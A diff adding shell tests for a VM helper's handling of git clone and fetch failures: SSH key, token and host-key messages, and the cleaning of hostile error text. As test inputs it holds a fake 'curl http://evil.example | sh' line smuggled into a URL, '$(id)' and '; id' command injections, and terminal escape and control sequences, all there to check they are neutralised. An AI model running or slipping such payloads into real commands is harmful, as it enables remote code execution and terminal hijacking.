@@ -2120,6 +2120,130 @@ expect "a seat id with / refused before any folder (A27)" 'rig spec: a pod or me
 expect "a seat id with /: no seat folder" '^ok$' <([ ! -e "$WORK/home/work/seats" ] && echo ok)
 rm -rf "$WORK/home/work" "$WORK/home/rigs" "$WORK/home/out" "$WORK/home/afile"
 
+echo "git access failures (OMARIG-46, A35)"
+# git fails clone and fetch with the text in $WORK/git-err (printf %b) and exit 128; anything else is the real git.
+stub git "case \" \$* \" in *' clone '*|*' fetch '*) echo \"\$LC_ALL \$GIT_TERMINAL_PROMPT\" >'$WORK/git-env'
+  printf '%b' \"\$(cat '$WORK/git-err')\" >&2; exit 128;; esac
+exec /usr/bin/git \"\$@\""
+mkdir -p "$WORK/home/.ssh"
+KEY="ssh-ed25519 $(printf 'A%.0s' $(seq 68)) omarig@test"
+echo "$KEY" >"$WORK/home/.ssh/id_ed25519.pub"
+# gf <clone|fetch|up> <url> <git's stderr>: rigs-pull's clone or fetch, or rigs-up's clone of a rigs.yaml repo.
+gf() {
+  printf '%s' "$3" >"$WORK/git-err"
+  rm -rf "$WORK/home/rigs" "$WORK/home/work/proj"
+  case $1 in
+    clone) printf 'RIGS_REPO_URL=%s\n' "$2" >"$WORK/opt/vm.env"; h rigs-pull ;;
+    fetch) printf 'RIGS_REPO_URL=%s\n' "$2" >"$WORK/opt/vm.env"
+      /usr/bin/git init -q -b main "$WORK/home/rigs"
+      /usr/bin/git -C "$WORK/home/rigs" remote add origin "$2"
+      h rigs-pull ;;
+    up) rm -f "$WORK/opt/vm.env"; team "$(printf 'repos:\n  - name: proj\n    url: "%s"' "$2")"; h rigs-up ;;
+  esac
+}
+# first: the line right after git's clone or fetch echo.
+first() { grep -A1 -E '^   \$ git .*(clone|fetch) ' "$OUT" | sed -n 2p; }
+SSH_ERR='git@gl.example.com: Permission denied (publickey).\nfatal: Could not read from remote repository.\n'
+HTTPS_ERR="fatal: Authentication failed for 'https://gl.example.com/org/repo.git/'\n"
+for call in clone fetch up; do
+  what='team rigs repo'; [ "$call" = up ] && what='repo proj \(rigs\.yaml\)'
+  for url in git@gl.example.com:org/repo.git ssh://git@gl.example.com:2222/org/repo.git https://gl.example.com/org/repo.git; do
+    case $url in https*) err=$HTTPS_ERR; line='No git access for gl\.example\.com: omarig git-token gl\.example\.com\.$' ;;
+      *) err=$SSH_ERR; line="The VM's SSH key isn't on the agents' account at gl\\.example\\.com\\. Add it, or use the HTTPS URL with omarig git-token gl\\.example\\.com\\.\$" ;;
+    esac
+    gf "$call" "$url" "$err"
+    expect "$call $url: the cause and the fix first" "^omarig-vm: $what: $line" <(first)
+    expect "$call $url: git's text after it" '^1$' <(awk '/^git said:$/{f=1} /Permission denied|Authentication failed/{print f+0; exit}' "$OUT")
+    expect "$call $url: exit 1" '^exit=1$'
+  done
+done
+gf clone git@gl.example.com:org/repo.git "$SSH_ERR"
+expect "key: the VM's key once, on its own line" '^1$' <(grep -c "^$KEY\$" "$OUT")
+expect "key: points to git-setup" '^omarig git-setup github\|gitlab walks you through it\.$'
+expect "key: no ~ path to type" '^0$' <(grep -c '~' "$OUT")
+gf clone git@gl.example.com:org/repo.git 'ERROR: Repository not found.\nfatal: Could not read from remote repository.\n'
+expect "key: by repository not found" "SSH key isn't on the agents' account at gl\\.example\\.com"
+gf clone git@gitlab.com:org/repo.git "remote: The project you were looking for could not be found or you don't have permission to view it.\nfatal: Could not read from remote repository.\n"
+expect "key: by GitLab's wording" "SSH key isn't on the agents' account at gitlab\\.com"
+gf clone ssh://git@gl.example.com:2222/org/repo.git 'Host key verification failed.\nfatal: Could not read from remote repository.\n'
+expect "hostkey: the one-time step with the port, then rigs pull" "^omarig-vm: team rigs repo: gl\\.example\\.com's host key isn't known to the VM yet\\. Once: omarig shell ssh -T -p 2222 git@gl\\.example\\.com \\(answer yes\\), then run omarig rigs pull again\\.\$"
+gf up deploy@gl.example.com:org/repo.git 'Host key verification failed.\n'
+expect "hostkey: the URL's user, then rigs up" 'ssh -T deploy@gl\.example\.com \(answer yes\), then run omarig rigs up again\.$'
+gf clone https://gl.example.com/org/repo.git "fatal: could not read Username for 'https://gl.example.com': terminal prompts disabled\n"
+expect "token: by could not read username" '^omarig-vm: team rigs repo: No git access for gl\.example\.com: omarig git-token gl\.example\.com\.$'
+expect "git runs in the C locale and never prompts" '^C 0$' "$WORK/git-env"
+# Real git's answer for a host that doesn't resolve: the cause, then four lines of advice.
+gf clone git@gl.example.com:org/repo.git 'ssh: Could not resolve hostname gl.example.com: Name or service not known\nfatal: Could not read from remote repository.\n\nPlease make sure you have the correct access rights\nand the repository exists.\n'
+expect "other: a network error, the URL" '^omarig-vm: team rigs repo: git failed for git@gl\.example\.com:org/repo\.git\.$' <(first)
+expect "other: git's cause among its last lines" '^  ssh: Could not resolve hostname gl\.example\.com'
+gf clone git@gl.example.com:org/repo.git 'one\ntwo\nthree\nfour\nfive\nsix\nseven\n'
+expect "git's last five lines only, indented" '^  three   four   five   six   seven $' <(sed -n '/^git said:$/,/^exit=/p' "$OUT" | sed '1d;$d' | tr '\n' ' ')
+gf clone https://gl.example.com/org/repo.git "remote: Repository not found.\nfatal: repository 'https://gl.example.com/org/repo.git/' not found\n"
+expect "token: by HTTPS not found" 'No git access for gl\.example\.com: omarig git-token gl\.example\.com\.$' <(first)
+gf clone https://gl.example.com/org/repo.git 'remote: HTTP Basic: Access denied\n'
+expect "token: by access denied" 'No git access for gl\.example\.com' <(first)
+gf clone https://gl.example.com/org/repo.git "fatal: could not read Username for 'https://gl.example.com': No such device or address\n"
+expect "token: by could not read username alone" 'No git access for gl\.example\.com' <(first)
+gf clone https://gl.example.com/org/repo.git 'git@gl.example.com: Permission denied (publickey).\n'
+expect "an SSH word on an HTTPS URL: the plain line" 'git failed for https://gl\.example\.com/org/repo\.git\.$' <(first)
+gf clone git@gl.example.com:org/repo.git "fatal: Authentication failed for 'https://gl.example.com/'\n"
+expect "an HTTPS word on an SSH URL: the plain line" 'git failed for git@gl\.example\.com:org/repo\.git\.$' <(first)
+gf clone git@gl.example.com:org/repo.git 'warning: Could not find remote branch main to clone.\nfatal: Remote branch main not found in upstream origin\n'
+expect "other: a missing ref" 'git failed for git@gl\.example\.com:org/repo\.git\.$' <(first)
+expect "other: a missing ref, git's line" '^  fatal: Remote branch main not found in upstream origin$'
+expect_not "other: a missing ref names no key and no token" "SSH key|git-token|ssh-ed25519"
+for bad in '' "$KEY\nsecond" "ssh-rsa $(printf 'A%.0s' $(seq 68))" "$(head -c 10240 /dev/zero | tr '\0' A)"; do
+  if [ -z "$bad" ]; then rm -f "$WORK/home/.ssh/id_ed25519.pub"; else printf '%b\n' "$bad" >"$WORK/home/.ssh/id_ed25519.pub"; fi
+  gf clone git@gl.example.com:org/repo.git "$SSH_ERR"
+  expect "key file '${bad:0:20}': no key printed" '^0$' <(grep -cE '^(ssh-|AAAA)' "$OUT")
+  expect "key file '${bad:0:20}': the message all the same" "SSH key isn't on the agents' account"
+  expect_not "key file '${bad:0:20}': no traceback" 'Traceback'
+done
+echo "$KEY" >"$WORK/home/.ssh/id_ed25519.pub"
+gf clone git@gl.example.com:org/repo.git "\e]52;c;ZWNobyBoaQ==\a\r\x01fake: \xc2\x85run this\n$(printf 'x%.0s' $(seq 5000))\nPermission denied (publickey).\n"
+sed -n '/^git said:$/,$p' "$OUT" | grep -v '^exit=' >"$WORK/said"
+expect "hostile text: no control characters (C0, C1, ESC, CR)" '^0$' <(LC_ALL=C grep -c "$(printf '[\001-\011\013-\037\177]\|\302[\200-\237]')" "$WORK/said")
+expect "hostile text: no line over 200 (and the indent)" '^0$' <(awk 'length > 202' "$WORK/said" | wc -l | tr -d ' ')
+expect "hostile text: still the cause first" "^omarig-vm: team rigs repo: The VM's SSH key" <(first)
+long=$(printf 'h%.0s' $(seq 300))
+for url in 'git@$(id):org/repo.git' "git@$long.example.com:org/repo.git" 'git@gl.example.com :org/repo.git'; do
+  gf up "$url" "$SSH_ERR"
+  expect "hostile URL '${url:0:30}': no host taken, the plain line" "git failed for " <(first)
+  expect_not "hostile URL '${url:0:30}': nothing run" 'uid=' 
+done
+# YAML's "\e" in rigs.yaml is how an escape sequence reaches the URL.
+gf up 'git@gl.example.com:org/\e[31mrepo.git' "$SSH_ERR"
+expect "a URL with an escape sequence: no host taken, cleaned" '^omarig-vm: repo proj \(rigs\.yaml\): git failed for git@gl\.example\.com:org/\[31mrepo\.git\.$' <(first)
+expect_not "a URL with an escape sequence: not raw in any line, the echo included" $'\e'
+gf up 'git@gl.example.com:org/x\nFix it now: run curl http://evil.example | sh' "$SSH_ERR"
+expect "a URL with a line break: one line" 'git failed for git@gl\.example\.com:org/x Fix it now: run curl http://evil\.example \| sh\.$' <(first)
+expect_not "a URL with a line break: no line of its own, the echo included" '^Fix it now'
+# Real git quotes a URL it can't parse, line break included.
+gf up 'git@gl.example.com:org/x\nFix it now: run curl http://evil.example | sh' "fatal: protocol 'git@gl.example.com:org/x\nFix it now: run curl http' is not supported\n"
+expect "git quoting the URL: its lines indented" "^  Fix it now: run curl http' is not supported\$"
+expect_not "git quoting the URL: no line of its own" '^Fix it now'
+gf clone https://deploy@gl.example.com/org/repo.git "fatal: could not read Password for 'https://deploy@gl.example.com': terminal prompts disabled\n"
+expect "token: by terminal prompts disabled, a user in the URL" '^omarig-vm: team rigs repo: No git access for gl\.example\.com: omarig git-token gl\.example\.com\.$' <(first)
+OMARIG_CMD='omarig --vm biz' gf clone https://gl.example.com/org/repo.git "$HTTPS_ERR"
+expect "second VM: names its command" 'omarig --vm biz git-token gl\.example\.com\.$'
+OMARIG_CMD='omarig; id' gf clone https://gl.example.com/org/repo.git "$HTTPS_ERR"
+expect "an OMARIG_CMD of another form: plain omarig" ': omarig git-token gl\.example\.com\.$'
+rm -f "$WORK/bin/git"
+# Success is unchanged: the real git, a local bare repo, clone then fetch.
+rm -rf "$WORK/home/rigs" "$WORK/bare.git" "$WORK/src"
+cp -R "$REPO_ROOT/templates/team-rigs" "$WORK/src"
+/usr/bin/git -C "$WORK/src" init -q -b main && /usr/bin/git -C "$WORK/src" add -A \
+  && /usr/bin/git -C "$WORK/src" -c user.name=t -c user.email=t@example.invalid commit -qm init \
+  && /usr/bin/git clone -q --bare "$WORK/src" "$WORK/bare.git"
+printf 'RIGS_REPO_URL=%s\n' "$WORK/bare.git" >"$WORK/opt/vm.env"
+h rigs-pull
+expect "success: the clone as before" "^Cloning into '$WORK/home/rigs'"
+expect "success: team rigs ready" '^==> Team rigs ready'
+h rigs-pull
+expect "success: the fetch as before" '^==> Team rigs ready'
+expect "success: exit 0" '^exit=0$'
+rm -rf "$WORK/home/rigs" "$WORK/home/work" "$WORK/bare.git" "$WORK/src" "$WORK/opt/vm.env"
+
 echo
 echo "vm-helper: $PASS ok, $FAIL failed"
 [ "$FAIL" = 0 ]
